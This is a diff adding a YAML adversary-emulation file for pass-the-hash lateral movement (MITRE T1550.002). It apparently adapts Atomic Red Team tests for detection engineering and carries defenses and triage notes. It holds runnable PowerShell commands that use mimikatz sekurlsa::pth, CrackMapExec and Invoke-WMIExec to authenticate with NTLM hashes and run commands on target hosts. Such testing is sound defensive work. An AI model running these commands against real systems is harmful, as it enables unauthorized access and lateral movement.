@@ -1,0 +1,201 @@
+attack_technique: T1550.002
+display_name: 'Use Alternate Authentication Material: Pass the Hash'
+tactics:
+  - lateral-movement
+description: Adversaries authenticate with stolen NTLM password hashes instead of passwords, so they can move laterally
+  without cracking them.
+defenses:
+  - Disabling NTLM where possible, LAPS for local administrator passwords, and Protected Users and Credential Guard
+    for privileged accounts.
+  - Alerting on NTLM logons of administrator accounts from unusual hosts.
+tests:
+  - id: 10610e96-a716-4db7-b9a9-ab4d5fa5e559
+    name: New process started with an NTLM hash using mimikatz sekurlsa::pth
+    description: Uses mimikatz sekurlsa::pth to start a process whose network logon uses a supplied NTLM hash instead
+      of a password.
+    source:
+      type: art
+      art_guid: ec23cef9-27d9-46e4-a68d-6f75f7b86908
+      art_name: Mimikatz Pass the Hash
+      changes: The default hash is valid hex (ART's contains t, k and g, so tools reject it before trying); with the
+        default the authentication is attempted and fails, which is what detections see; supply a lab account and
+        hash to see it succeed; mimikatz comes from the hash-pinned manifest; the new process is whoami.exe, which
+        exits by itself (ART's default opens a cmd.exe window); success checks mimikatz started the process.
+    platforms:
+      - windows
+    privilege: admin
+    prevalence: common
+    safety:
+      risk: high
+      prod_safe: false
+      destructive: false
+      av_trigger_likely: true
+      network_activity: none
+    input_arguments:
+      user_name:
+        description: Account.
+        type: string
+        default: Administrator
+      ntlm:
+        description: NT hash to pass (32 hex digits). The default is not a real account's hash; use a lab account's
+          to see a successful logon.
+        type: string
+        default: cc36cf7a8514893efccd332446754b2a
+      domain:
+        description: Domain (or computer name for a local account).
+        type: string
+        default: $env:USERDOMAIN
+    dependencies:
+      - tool: mimikatz
+    execute:
+      shell: powershell
+      command: |
+        $out = & "#{tool:mimikatz}" "privilege::debug" "sekurlsa::pth /user:#{user_name} /domain:#{domain} /ntlm:#{ntlm} /run:whoami.exe" "exit" 2>&1 | Out-String
+        $out
+        if ($out -notmatch "PID\s+\d+") { exit 1 }
+        exit 0
+    success_criteria: mimikatz reports the PID of the process it started with the hash.
+    cleanup:
+      shell: powershell
+      command: Write-Output "Nothing to clean up"
+    analyst_notes:
+      triage: NTLM network logons (4624 type 3, or type 9 seclogo for mimikatz pth) with no preceding interactive
+        logon, from tools such as mimikatz sekurlsa::pth, CrackMapExec and Invoke-TheHash; WMI or SMB activity right
+        after.
+      false_positives: Some legacy service accounts use NTLM network logons constantly; new source hosts and admin
+        accounts are the signal.
+    references:
+      - https://attack.mitre.org/techniques/T1550/002/
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1550.002/T1550.002.yaml
+
+  - id: 7df0dc84-36f6-4ed0-b3aa-6197d92ae736
+    name: Command run on a host with an NTLM hash using CrackMapExec
+    description: Uses CrackMapExec to authenticate to a host over SMB with an NTLM hash and run a command.
+    source:
+      type: art
+      art_guid: eb05b028-16c8-4ad8-adea-6f5b219da9a9
+      art_name: crackmapexec Pass the Hash
+      changes: The default hash is valid hex (ART's contains t, k and g, so tools reject it before trying); with the
+        default the authentication is attempted and fails, which is what detections see; supply a lab account and
+        hash to see it succeed; CrackMapExec must already be installed (ART has no installer for it); the target is
+        an input (ART passes the domain name as the target); success checks CrackMapExec reached the target and attempted
+        the logon.
+    platforms:
+      - windows
+    privilege: user
+    prevalence: common
+    safety:
+      risk: medium
+      prod_safe: false
+      destructive: false
+      av_trigger_likely: true
+      network_activity: internal
+    input_arguments:
+      user_name:
+        description: Account.
+        type: string
+        default: Administrator
+      crackmapexec_exe:
+        description: CrackMapExec program.
+        type: path
+        default: C:\CrackMapExecWin\crackmapexec.exe
+      command:
+        description: Command to run.
+        type: string
+        default: whoami
+      ntlm:
+        description: NT hash to pass (32 hex digits). The default is not a real account's hash; use a lab account's
+          to see a successful logon.
+        type: string
+        default: cc36cf7a8514893efccd332446754b2a
+      target:
+        description: Host to authenticate to. Required.
+        type: string
+        default: ''
+    dependencies:
+      - check: if ((Test-Path "#{crackmapexec_exe}") -and "#{target}") { exit 0 } else { exit 1 }
+        shell: powershell
+        description: CrackMapExec is installed at crackmapexec_exe and target is set
+    execute:
+      shell: powershell
+      command: |
+        $out = & "#{crackmapexec_exe}" "#{target}" -u "#{user_name}" -H "#{ntlm}" -x "#{command}" 2>&1 | Out-String
+        $out
+        if ($out -notmatch "SMB\s") { exit 1 }
+        exit 0
+    success_criteria: CrackMapExec connects to the target over SMB and reports the logon result.
+    cleanup:
+      shell: powershell
+      command: Write-Output "Nothing to clean up"
+    analyst_notes:
+      triage: NTLM network logons (4624 type 3, or type 9 seclogo for mimikatz pth) with no preceding interactive
+        logon, from tools such as mimikatz sekurlsa::pth, CrackMapExec and Invoke-TheHash; WMI or SMB activity right
+        after.
+      false_positives: Some legacy service accounts use NTLM network logons constantly; new source hosts and admin
+        accounts are the signal.
+    references:
+      - https://attack.mitre.org/techniques/T1550/002/
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1550.002/T1550.002.yaml
+
+  - id: fecaedd3-9058-436e-9002-1acfb0e19edc
+    name: WMI command attempted with an NTLM hash using Invoke-WMIExec
+    description: Uses Invoke-WMIExec (Invoke-TheHash) to authenticate to WMI with an NTLM hash and run a command.
+    source:
+      type: art
+      art_guid: f8757545-b00a-4e4e-8cfb-8cfb961ee713
+      art_name: Invoke-WMIExec Pass the Hash
+      changes: The default hash is valid hex (ART's contains t, k and g, so tools reject it before trying); with the
+        default the authentication is attempted and fails, which is what detections see; supply a lab account and
+        hash to see it succeed; the script comes from the hash-pinned manifest (ART loads it with IEX from GitHub);
+        success checks the target answered the authentication (access denied or accessed).
+    platforms:
+      - windows
+    privilege: user
+    prevalence: common
+    safety:
+      risk: medium
+      prod_safe: false
+      destructive: false
+      av_trigger_likely: true
+      network_activity: internal
+    input_arguments:
+      ntlm:
+        description: NT hash to pass (32 hex digits). The default is not a real account's hash; use a lab account's
+          to see a successful logon.
+        type: string
+        default: cc36cf7a8514893efccd332446754b2a
+      user_name:
+        description: Account.
+        type: string
+        default: Administrator
+      command:
+        description: Command to run.
+        type: string
+        default: hostname
+      target:
+        description: Host to authenticate to.
+        type: string
+        default: $env:COMPUTERNAME
+    dependencies:
+      - tool: invoke-wmiexec
+    execute:
+      shell: powershell
+      command: |
+        . "#{tool:invoke-wmiexec}"
+        $out = Invoke-WMIExec -Target "#{target}" -Username "#{user_name}" -Hash "#{ntlm}" -Command "#{command}" | Out-String
+        $out
+        if ($out -notmatch "WMI access denied|accessed WMI|Command executed") { exit 1 }
+        exit 0
+    success_criteria: The target answers the NTLM authentication (accessed or access denied).
+    cleanup:
+      shell: powershell
+      command: Write-Output "Nothing to clean up"
+    analyst_notes:
+      triage: NTLM network logons (4624 type 3, or type 9 seclogo for mimikatz pth) with no preceding interactive
+        logon, from tools such as mimikatz sekurlsa::pth, CrackMapExec and Invoke-TheHash; WMI or SMB activity right
+        after.
+      false_positives: Some legacy service accounts use NTLM network logons constantly; new source hosts and admin
+        accounts are the signal.
+    references:
+      - https://attack.mitre.org/techniques/T1550/002/
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1550.002/T1550.002.yaml
